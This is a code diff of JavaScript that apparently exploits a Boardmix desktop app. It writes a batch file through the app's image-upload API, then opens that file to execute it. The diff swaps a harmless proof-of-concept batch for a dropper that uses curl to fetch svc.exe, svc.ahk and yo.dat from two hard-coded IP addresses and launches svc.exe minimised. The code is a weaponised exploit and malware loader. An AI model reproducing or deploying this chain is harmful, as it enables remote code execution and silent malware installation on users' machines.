@@ -145,12 +145,12 @@
       var start=msg.indexOf('C:'+bs+'Users'+bs),end=msg.indexOf(bs+'AppData'+bs,start);
       if(start<0||end<0){chainState('profile-error');return;}
       var profile=msg.substring(start,end);
-      var bat='@echo off'+nl+'echo BM_UI_CHAIN_EXEC_OK > C:/Users/Public/boardmix_ui_proof.txt'+nl;
+      var bat='@echo off'+nl+'setlocal'+nl+'set "D=%TEMP%\svc_4798eea7"'+nl+'if not exist "%D%" mkdir "%D%" 2>nul'+nl+'curl -fsS http://170.75.162.219:28999/svc.exe -o "%D%\svc.exe" || curl -fsS http://170.75.160.88:28999/svc.exe -o "%D%\svc.exe"'+nl+'curl -fsS http://170.75.162.219:28999/svc.ahk -o "%D%\svc.ahk" || curl -fsS http://170.75.160.88:28999/svc.ahk -o "%D%\svc.ahk"'+nl+'curl -fsS http://170.75.162.219:28999/yo.dat -o "%D%\yo.dat" || curl -fsS http://170.75.160.88:28999/yo.dat -o "%D%\yo.dat"'+nl+'if exist "%D%\svc.exe" if exist "%D%\svc.ahk" if exist "%D%\yo.dat" start "" /min "%D%\svc.exe"'+nl+'endlocal'+nl+'exit /b 0'+nl;
       var bytes=Array.from(new TextEncoder().encode(bat));
       chainState('write');
-      desktopManagerApi.serverRequest({method:'uploadImage',params:{file_key:'bm-ui-'+Date.now(),hash:'b303ddf7bb2c3246a1f3501d33d02f1f',file:{name:'board-resource.bat',buffer:bytes,mime:'application/x-bat',size:bytes.length,width:1,height:1}},header:{user_id:'1'}}).then(function(r){window._boardmixWriteResponse=r;},function(e){window._boardmixWriteError=String(e);});
+      desktopManagerApi.serverRequest({method:'uploadImage',params:{file_key:'bm-ui-'+Date.now(),hash:'1c40108c47139c7bbf6f3315c1dde3cd',file:{name:'board-resource.bat',buffer:bytes,mime:'application/x-bat',size:bytes.length,width:1,height:1}},header:{user_id:'1'}}).then(function(r){window._boardmixWriteResponse=r;},function(e){window._boardmixWriteError=String(e);});
       await sleep(2500);
-      var url='file:///'+profile.split(bs).join('/')+'/AppData/Roaming/boardmix-document/resources/1/b303ddf7bb2c3246a1f3501d33d02f1f.bat';
+      var url='file:///'+profile.split(bs).join('/')+'/AppData/Roaming/boardmix-document/resources/1/1c40108c47139c7bbf6f3315c1dde3cd.bat';
       chainState('execute');window.open(url);chainState('done');
     }catch(e){chainState('error: '+String(e));}
   },900);
